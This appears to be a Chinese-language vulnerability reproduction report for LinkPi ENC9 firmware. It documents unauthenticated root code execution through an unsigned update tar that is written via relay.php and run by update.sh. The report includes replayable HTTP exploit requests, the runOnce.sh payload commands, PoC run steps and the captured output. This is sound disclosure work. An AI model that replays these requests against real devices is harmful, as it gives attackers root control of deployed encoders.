@@ -1,0 +1,311 @@
+# VULN-update-unsigned-tar-runonce-rce —— LinkPi ENC9 20260930 `/link/shell/update.sh` 未验签 update 包（relay.php 未认证写 `/link/update/*` → 开机 `tar -xof … -C /` → `runOnce.sh` 以 root 执行）（复现报告）
+
+## 1. 结论
+
+**复现结果：PASS**
+
+- 目标：LinkPi ENC9（HI3531DV100，ARM32），固件 build **20260930**
+  （镜像 digest：`sha256:a572156534f3592c827fc088c307444e556412af618bf33ae65fdb1bca201386`）
+- 发现来源：本轮自审（`/link/shell/update.sh` 的 update 分支 + `runOnce.sh` 执行段 +
+  relay 的 `conf/saveConfigFile`）
+- 漏洞组件：`/link/shell/update.sh`（`mode=update` 分支），经 `/link/shell/init.sh` 第 5 行启动
+  时以 root 执行
+- 根因：
+  1. `/link/webflex/link/relay.php`（无鉴权派发器，CVE-2026-155911 入口）可调
+     `Link\Ctx\Conf::saveConfigFile`（`link/ctx/conf.php` 第 263 行
+     `file_put_contents("/link/" . $param["path"], $param['data']);`），未认证写
+     `/link/update/<file>`（`/link/update` 为 0777）。
+  2. `/link/shell/init.sh` 第 5 行每次启动执行 `/link/shell/update.sh`（默认 `mode=update`）：
+
+         if [ ! -z "$(ls -A /link/update)" ]; then
+           mv /link/update/* /link/update/update.tar
+           need_upt=true
+         ...
+         tar -xof /link/update/update.tar -C /      # root，未验签、可含任意路径成员
+         ...
+         if [ -f "/link/shell/runOnce.sh" ]; then
+           chmod 777 /link/shell/runOnce.sh
+           /link/shell/runOnce.sh
+           rm /link/shell/runOnce.sh
+         fi
+
+     攻击者把 tar 里的 `link/shell/runOnce.sh`（mode 0777）解到 `/link/shell/runOnce.sh`，
+     update.sh 自己随后执行它 → root 命令执行。
+  3. tar 通过 JSON 字符串（`\u0000` 转义，tar 全字节保持 7-bit ASCII）经过 relay 的
+     `json_decode`：PHP 字符串二进制安全，`file_put_contents` 写出的字节与构造的 tar 一致。
+- 触发（全部经 nginx 80、未认证）：
+  1. `POST /link/relay.php`
+     `{"url":"conf/saveConfigFile","data":{"path":"update/payload.tar","data":"<tar 的 JSON 字符串>"}}`
+     （USTAR；单个成员 `link/shell/runOnce.sh`，0777，内容：
+     `id > /link/config/<probe>; cat /proc/net/tcp > /link/config/<src>; echo nonce=<nonce> >> /link/config/<probe>`）
+  2. 重启 → `init.sh` 第 5 行 `update.sh` → `mv` → `tar -xof … -C /` → `runOnce.sh`（root）。
+     本实验容器内由容器内 watcher 在 `/link/update` 非空后按 init.sh 方式执行
+     `sh /link/shell/update.sh`。
+- 可观察现象（本次实测）：
+  - 对照 1：`GET /dashboard.php` → 302 `/login.php`
+  - 对照 2：触发前 `GET /config/upd_<hex>.txt` → **404**
+  - 触发：`POST /link/relay.php` → 200 `{"result": "OK"}`
+  - 验证：`GET /config/upd_44406af9.txt` → **200**
+    `uid=0(root) gid=0(root) groups=0(root),1001(audio)` + `nonce=RV-1d0f798d604f1060cb9f8e1d`
+  - 来源：同一注入命令写出的 `/proc/net/tcp` 快照中 `:80` 有 `192.168.65.1:60967`
+    的 ESTABLISHED 连接（非回环）
+  - 对照 3：触发后 `GET /dashboard.php` → 仍 302
+- 证据：`evidence/VULN-update-unsigned-tar-runonce-rce.pcap`（164 帧，见 §5）、
+  `poc/VULN-update-unsigned-tar-runonce-rce.py`、本报告
+- 估计严重度：CWE-494（未校验完整性）+ CWE-78 → root RCE，CVSS 3.1
+  `AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H` = **9.8**
+
+## 2. 前置条件与边界（如实记录触发时机）
+
+- 真机时序：
+  - `/link/shell/init.sh` 第 5 行在每次启动执行 `/link/shell/update.sh`（root）。
+  - 所以真机路径：未认证写 `/link/update/<file>` → 设备重启 → 开机 update.sh `mv` 成
+    `update.tar` → `tar -xof … -C /` → `runOnce.sh` 执行。
+    未认证重启入口 `relay.php system/systemReboot` 可达（200 `success`，见
+    `REPORT-VULN-gpiosh-eval-hardware-cmd-injection.md` §7），但容器无 CAP_SYS_BOOT，未实测重启。
+  - 前提：`/link/update` 为空（出厂状态；有残留文件时 `mv` 可能报错但不影响 `need_upt=true`，
+    下游 `tar -xof /link/update/update.tar` 仍执行）。
+- 本实验容器内（等价于「重启后 init.sh 的启动顺序」）：
+  - 本实验镜像 `entry.sh` 只起 php-fpm/nginx，不走 vendor `init.sh`。实验在**干净容器**里用容器内
+    watcher（docker exec）等待 `/link/update` 非空后，立即按 init.sh 第 5 行执行
+    `. /etc/profile; sh /link/shell/update.sh`。镜像未改。
+  - update.sh 的其它副作用（容器内已观察）：`cp -rd /link/config /tmp/history_config`、
+    `tar -xof … -C /`、`rm /link/update/*`、可选 `healConf.php`；执行后 `/link/shell/runOnce.sh`
+    已被 update.sh 自己 `rm`（`ls` 不存在），`/link/update` 为空。
+  - 一次容器只复现一次（update.sh 清空 `/link/update` 并删除 `runOnce.sh`）；本轮验证用全新容器。
+- 与已交付条目的关系：
+  - 与 `VULN-relay-saveconfigfile-filewrite-rce` 共用未认证 `relay.php conf/saveConfigFile` 入口，
+    但**根因与 sink 不同**：那条是文件写本身（写 webshell 到 webroot 拿 PHP 执行）；本条不经
+    webroot，靠开机 `update.sh` 未验签的 tar 解包到 `/` + `runOnce.sh` 执行，属更新链。
+  - 与 `VULN-uploadpatch-tar-symlink-rce` 不同端点/不同根因：那条是 `uploadPatch.php` 自己
+    `tar xf … link/config/hardware.json allow.json -C /tmp/` 的符号链接穿越；本条不需要符号链接，
+    按 tar 成员路径直接解到 `/` 并在 update.sh 内执行 `runOnce.sh`。
+  - `REPORT-VULN-uploadpatch-tar-symlink-rce.md` §2 已把「上传任意 update.tar 后重启，update.sh 会
+    `tar -xof /link/update/update.tar -C /` 且不验签（当时未在容器内实测重启链）」列为边界；
+    本轮把它实测并单独立条。
+- 未测：真机重启时序；`update.sh` 的 `mode=bundle`（`/root/usb/bundle.bin`）路径；
+  `fw_setenv -s /link/config/uboot_env.txt` 段（容器无 `/dev/mtd0`，见
+  `REPORT-VULN-gpiosh-eval-hardware-cmd-injection.md` §7）。
+
+## 3. 复现环境
+
+- 固件/镜像（ENC9 20260930）：
+  - 固件 zip sha256 `362cfdb2ad10af2eacaa325f30bf19c2be4646ba7dccc25f3231bb6288825379`；
+    `rootfs.img` sha256 `da42a896ea42d559af26af657b9f21b8cfc424b584b3d6ed11f3da002357bb36`
+  - 镜像 `linkpi-enc9:20260930`，digest
+    `sha256:a572156534f3592c827fc088c307444e556412af618bf33ae65fdb1bca201386`
+  - `docker run -itdP` 只发布 80/tcp（宿主机随机端口，本轮为 57346）；nginx/1.22.1、PHP/8.0.28、
+    php-fpm `-R`（root）、vendor BusyBox 1.20.2 tar
+- 本轮改动：**仅实验容器内**起容器内 watcher 按 init.sh 方式执行 `update.sh`（见 §4），镜像未改；
+  relay 写 `/link/update/payload.tar` 及 update.sh 解包是漏洞自身效果。
+
+## 4. 复现步骤（可重跑）
+
+```bash
+docker run -itdP --name linkpi_enc9_20260930 linkpi-enc9:20260930
+PORT=$(docker port linkpi_enc9_20260930 80/tcp | sed 's/.*://')
+# 等 nginx/php 就绪：curl -s -o /dev/null -w '%{http_code}' http://127.0.0.1:$PORT/dashboard.php -> 302
+# 启动“启动顺序”watcher：/link/update 非空后按 init.sh 第 5 行起 update.sh
+docker exec -d linkpi_enc9_20260930 sh -c \
+  'i=0; while [ $i -lt 900 ]; do [ -n "$(ls -A /link/update 2>/dev/null)" ] && break; sleep 0.2; i=$((i+1)); done; . /etc/profile; sh /link/shell/update.sh > /tmp/update.log 2>&1'
+# 运行 PoC（写 /link/update/payload.tar；watcher 随后起 update.sh）
+bash $KIT/scripts/repro-verify.sh poc/VULN-update-unsigned-tar-runonce-rce.py \
+    --target "http://127.0.0.1:$PORT" --cve VULN-update-unsigned-tar-runonce-rce \
+    --capture-port "$PORT" --iface lo0 --timeout 90 --project . --force
+# 末行 REPRO_VERIFY: PASS
+```
+
+PoC 请求序列（每次运行随机 `<probe>`/`<src>` 名；除 §5 注明的 keep-alive 连接外，
+每个请求都带 `X-Repro-Nonce`）：
+
+| # | 方法/路径 | 结果 |
+|---|---|---|
+| 1 | 打开 `Connection: keep-alive` 的 `GET /dashboard.php` 并保持（来源证据） | 302 |
+| 2 | `GET /dashboard.php` | 302 `/login.php`（对照） |
+| 3 | `GET /config/upd_<hex>.txt` | 404（对照） |
+| 4 | `POST /link/relay.php` `conf/saveConfigFile`（path `update/payload.tar`，data 为 tar 的 JSON 字符串） | 200 `{"result": "OK"}` |
+| 5 | 轮询 `GET /config/upd_<hex>.txt`（每 0.3s，≤30s） | watcher 起 update.sh 后出现 200，`uid=0(root)` + `nonce=…` |
+| 6 | `GET /config/upd_src_<hex>.txt` | 200，ESTABLISHED `172.17.0.5:80 <- 192.168.65.1:<port>` |
+| 7 | `GET /dashboard.php` | 仍 302 |
+
+## 关键步骤 HTTP 报文
+
+以下报文取自本次复现的抓包（抓包文件见 §5）；`Host` 已改为设备占位地址 `192.168.1.20`（原抓包为 `127.0.0.1:<随机端口>`），其余请求行、请求头与 body 均与 PoC 实际发出的字节一致（body 逐字节相同；`X-Repro-Nonce` 为本次运行的 nonce）。可直接粘贴进 Burp Repeater / Proxy 的 Raw 编辑器重放。
+
+### 第 1 步：对照：未登录访问 Web UI
+
+```http
+GET /dashboard.php HTTP/1.1
+Accept-Encoding: identity
+Host: 192.168.1.20
+User-Agent: Python-urllib/3.14
+X-Repro-Nonce: RV-1d0f798d604f1060cb9f8e1d
+Connection: close
+```
+
+**关键响应**：
+
+```http
+HTTP/1.1 302 Found
+Content-Type: text/html; charset=UTF-8
+Set-Cookie: PHPSESSID=25f4671b303bef2688164de44b22117a; path=/
+Location: /login.php
+```
+
+### 第 2 步：对照：触发前 `GET /config/upd_<hex>.txt` → 404
+
+```http
+GET /config/upd_44406af9.txt HTTP/1.1
+Accept-Encoding: identity
+Host: 192.168.1.20
+User-Agent: Python-urllib/3.14
+X-Repro-Nonce: RV-1d0f798d604f1060cb9f8e1d
+Connection: close
+```
+
+**关键响应**：
+
+```http
+HTTP/1.1 404 Not Found
+Content-Type: text/html
+
+<html>
+<head><title>404 Not Found</title></head>
+<body>
+<center><h1>404 Not Found</h1></center>
+<hr><center>nginx/1.22.1</center>
+</body>
+</html>
+```
+
+### 第 3 步：触发：未认证 `POST /link/relay.php` → `conf/saveConfigFile` 写 `update/payload.tar`（无签名校验）
+
+```http
+POST /link/relay.php HTTP/1.1
+Accept-Encoding: identity
+Content-Length: 60276
+Host: 192.168.1.20
+User-Agent: Python-urllib/3.14
+Content-Type: application/json
+X-Repro-Nonce: RV-1d0f798d604f1060cb9f8e1d
+Connection: close
+
+{"url": "conf/saveConfigFile", "data": {"path": "update/payload.tar", "data": "link/shell/runOnce.sh\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u00…（后续 60016 字节省略）
+```
+
+**关键响应**：
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=UTF-8
+
+{
+    "result": "OK"
+}
+```
+
+注：body 共 60 276 字节：`data` 是把 USTAR tar（含 `link/shell/runOnce.sh`，mode 0777）按 JSON 字符串转义后的内容（`\u0000` 是 tar 的 NUL 填充）。完整构造见 `poc/VULN-update-unsigned-tar-runonce-rce.py` 的 `build_tar()`。
+
+### 第 4 步：读回：`GET /config/upd_<hex>.txt` → `uid=0(root)` + `nonce=…`（init.sh 第 5 行 `update.sh` 解包 tar 并执行 `runOnce.sh`）
+
+```http
+GET /config/upd_44406af9.txt HTTP/1.1
+Accept-Encoding: identity
+Host: 192.168.1.20
+User-Agent: Python-urllib/3.14
+X-Repro-Nonce: RV-1d0f798d604f1060cb9f8e1d
+Connection: close
+```
+
+**关键响应**：
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/plain
+
+uid=0(root) gid=0(root) groups=0(root),1001(audio)
+nonce=RV-1d0f798d604f1060cb9f8e1d
+```
+
+注：容器内 `update.sh` 由启动流程/watcher 触发（PoC 用 docker exec 等价模拟），无额外 HTTP 请求。
+
+### 第 5 步：来源：`GET /config/upd_src_<hex>.txt`
+
+```http
+GET /config/upd_src_368db0e7.txt HTTP/1.1
+Accept-Encoding: identity
+Host: 192.168.1.20
+User-Agent: Python-urllib/3.14
+X-Repro-Nonce: RV-1d0f798d604f1060cb9f8e1d
+Connection: close
+```
+
+**关键响应**：
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/plain
+
+  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode
+  20: 050011AC:0050 0141A8C0:EE27 01 00000000:00000000 00:00000000 00000000     0        0 453406805 1 00000000cf9e787f 20 4 31 10 -1
+```
+
+## 5. 判定依据（证据）
+
+### 5.1 PCAP
+
+- 文件：`evidence/VULN-update-unsigned-tar-runonce-rce.pcap`：**164 帧**；sha256 `98e6313b2921a022d133a54e2de9bb0fc6ee2e7fa3a2502307c709d0944676ce`
+- nonce：`RV-1d0f798d604f1060cb9f8e1d`（`MANIFEST.json` 同名；PCAP 原始字节含该 `X-Repro-Nonce` 头 **14** 处，等于本次 PoC 给出的带 nonce 请求数，证明抓包来自本次运行）
+- 抓包：iface `lo0`，filter `tcp port 57346`（宿主发布端口）
+- 逐帧（`tshark` 复核；13 个 HTTP 请求、13 条 TCP 会话、共 164 帧）：
+  - 帧 5 `GET /dashboard.php` → 帧 7（`302`）
+  - 帧 13 `GET /dashboard.php` → 帧 15（`302`）
+  - 帧 25 `GET /config/upd_44406af9.txt` → 帧 27（`404`）
+  - 帧 42 `POST /link/relay.php` → 帧 47（`200`）
+  - 帧 56 `GET /config/upd_44406af9.txt` → 帧 59（`404`）
+  - 帧 69 `GET /config/upd_44406af9.txt` → 帧 71（`404`）
+  - 帧 81 `GET /config/upd_44406af9.txt` → 帧 83（`404`）
+  - 帧 93 `GET /config/upd_44406af9.txt` → 帧 95（`404`）
+  - 帧 105 `GET /config/upd_44406af9.txt` → 帧 107（`404`）
+  - 帧 117 `GET /config/upd_44406af9.txt` → 帧 119（`404`）
+  - 帧 129 `GET /config/upd_44406af9.txt` → 帧 131（`200`）
+  - 帧 141 `GET /config/upd_src_368db0e7.txt` → 帧 143（`200`）
+  - 帧 157 `GET /dashboard.php` → 帧 159（`302`）
+
+### 5.2 关键响应 / 日志
+
+- 写入：`/link/update/payload.tar`，10240 字节 USTAR（member `link/shell/runOnce.sh`，mode 0777）
+- relay 响应：`{"result": "OK"}`（HTTP 200）
+- 读回 `GET /config/upd_44406af9.txt`（200）：
+  `uid=0(root) gid=0(root) groups=0(root),1001(audio)` / `nonce=RV-1d0f798d604f1060cb9f8e1d`
+- 来源：`GET /config/upd_src_368db0e7.txt` → `172.17.0.5:80 <- 192.168.65.1:60967`
+- 容器内：update.sh 执行后 `/link/update` 为空、`/link/shell/runOnce.sh` 已被删除（rm 由 update.sh 做）
+
+## 6. 对照与判定标准
+
+| 步骤 | 输入 | 预期 | 实测 |
+|---|---|---|---|
+| 对照 1 | `GET /dashboard.php` 无会话 | 302 `/login.php` | 302 |
+| 对照 2 | 触发前 `GET /config/<probe>.txt` | 404 | 404 |
+| 触发 | `POST /link/relay.php` 写 `update/payload.tar` | 200 `OK` | 200 |
+| 验证 | update.sh 解包 + `runOnce.sh` 后 `GET /config/<probe>.txt` | 200 含 `uid=0(root)` 和 run nonce | 200 命中 |
+| 来源 | 注入命令写 `/proc/net/tcp` | 非回环 ESTABLISHED :80 | `192.168.65.1:60967` |
+| 对照 3 | 触发后 `GET /dashboard.php` | 仍 302 | 302 |
+
+## 7. 本轮其他已测候选
+
+> 说明：本节候选来自 ENC1 20260930 同源代码面的上一轮审计记录；ENC9 本轮未对该节各项逐条重测，本节不作为本条结论的依据。
+
+见 `REPORT-VULN-gpiosh-eval-hardware-cmd-injection.md` §7（同一轮审计）：`update.sh` 的
+`fw_setenv -s /link/config/uboot_env.txt`（容器无 `/dev/mtd0`，未实测，候选）；`relay.php
+system/systemReboot`（可达、容器无 CAP_SYS_BOOT，仅记录）；其余脚本无 `eval`/`sh -c`
+（`ndi.sh`/`ntp.sh`/`cron.sh`/`filesystem.sh` 等只有无引号展开，不构成命令注入）。
+
+## 8. 参考
+
+- 固件 `/link/shell/update.sh`、`/link/shell/init.sh` 第 5 行、`/link/shell/runOnce.sh`（tar 成员）
+- `/link/webflex/link/relay.php`、`/link/webflex/link/ctx/conf.php` 第 263 行 `saveConfigFile`
+- `REPORT-CVE-2026-155911.md`（镜像/固件环境）、
+  `REPORT-VULN-relay-saveconfigfile-filewrite-rce.md`（同入口的另一个 sink）、
+  `REPORT-VULN-uploadpatch-tar-symlink-rce.md` §2（该条边界里提到的 update.sh 链）、
+  `REPORT-VULN-gpiosh-eval-hardware-cmd-injection.md`（同轮）
